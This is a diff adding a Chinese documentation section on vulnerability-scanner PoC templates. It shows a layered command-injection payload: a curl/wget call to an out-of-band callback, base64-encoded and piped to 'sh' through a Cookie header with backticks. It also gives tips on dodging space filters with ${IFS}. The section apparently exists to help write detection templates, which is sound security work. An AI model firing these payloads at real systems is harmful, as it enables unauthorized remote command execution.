@@ -168,6 +168,39 @@ set:
   today: shortyear() + "-" + month() + "-" + day()
 ```
 
+实战示例（多层 payload 组合后写入 Header）：
+```yaml
+set:
+  payload: |
+    "curl -s " + oob.DNS + " || wget -qo- " + oob.DNS
+  base64payload: base64(payload)
+  cookiepayload: |
+    "echo${IFS}" + base64payload + "|base64${IFS}-d|sh"
+
+rules:
+  r0:
+    request:
+      method: GET
+      path: /test
+      headers:
+        X: "{{payload}}"
+        Cookie: "`{{cookiepayload}}`"
+    expression: true
+expression: r0()
+```
+
+这个写法适合“先在 `set` 里拼好字符串，再在请求头里复用”的场景，重点有 4 个：
+- `payload`：先拼出基础命令，这里把 `{{oob.DNS}}` 当作回连地址嵌进去
+- `base64payload`：再对上一步结果做 `base64(...)`，方便构造二次执行链
+- `cookiepayload`：继续拼接成 shell 可执行片段，然后放进 `Cookie` 等头部里
+- `headers`：最终通过 `{{payload}}`、`{{cookiepayload}}` 引用变量，避免把长 payload 直接写死在请求里
+
+实战建议：
+- 需要回连时，直接在 `set` 或请求体里使用 `oob.DNS` / `oob.HTTP`，不需要手动初始化 `oob`
+- 命令中如果需要空格绕过，优先用 `${IFS}` 这类写法；注意要写成字符串拼接的一部分
+- 多层 payload 建议拆成 `payload -> 编码后 payload -> 最终利用 payload` 三段，调试和复用都更清晰
+- 如果要在 Header 里使用反引号、引号、管道符，优先先在 `set` 里完成拼接，再通过模板变量引用
+
 ### Rules 规则与 Request
 HTTP 请求字段：
 - `method`：GET/POST/PUT/DELETE/HEAD/OPTIONS/PATCH
